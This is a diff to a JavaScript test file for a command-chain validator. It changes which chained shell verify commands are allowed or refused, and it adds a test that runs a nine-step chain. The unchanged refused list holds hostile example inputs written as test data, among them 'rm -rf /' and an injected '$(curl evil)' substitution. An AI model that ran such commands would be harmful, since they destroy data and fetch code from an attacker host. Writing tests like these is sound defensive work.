@@ -939,6 +939,7 @@ test('verify chains: allowed only when every step is allowed on its own', () => 
     'npm run test:a && node scripts/test-b.mjs',
     'cd sub && node scripts/a.mjs && npm test',
     'node --check lib/a.js && git diff --check',
+    Array.from({ length: 9 }, () => 'node --check lib/a.js').join(' && '),
   ];
   const refused = [
     'node scripts/a.mjs && rm -rf /',
@@ -949,7 +950,7 @@ test('verify chains: allowed only when every step is allowed on its own', () => 
     '&& node scripts/a.mjs',
     'cd /abs && node scripts/a.mjs',
     'node scripts/a.mjs && $(curl evil)',
-    Array.from({ length: 9 }, () => 'node --check lib/a.js').join(' && '),
+    'GIT_DIR=../other/.git git diff --check',
   ];
   for (const verify of allowed) {
     assert.equal(parseVerifyChain(verify).ok, true, verify);
@@ -964,6 +965,8 @@ test('verify chains: allowed only when every step is allowed on its own', () => 
 });
 
 test('verify chains: run in order and stop at the first failing step', () => {
+  const nine = Array(9).fill('node --check lib/auto-accept-certified.js').join(' && ');
+  assert.equal(runVerifyCommand(nine, process.cwd()).ok, true);
   const ok = runVerifyCommand('node --check lib/auto-accept-certified.js && node --check lib/trust-tiers.js', process.cwd());
   assert.equal(ok.ok, true, JSON.stringify(ok));
   const failed = runVerifyCommand('node --check lib/does-not-exist.js && node --check lib/trust-tiers.js', process.cwd());
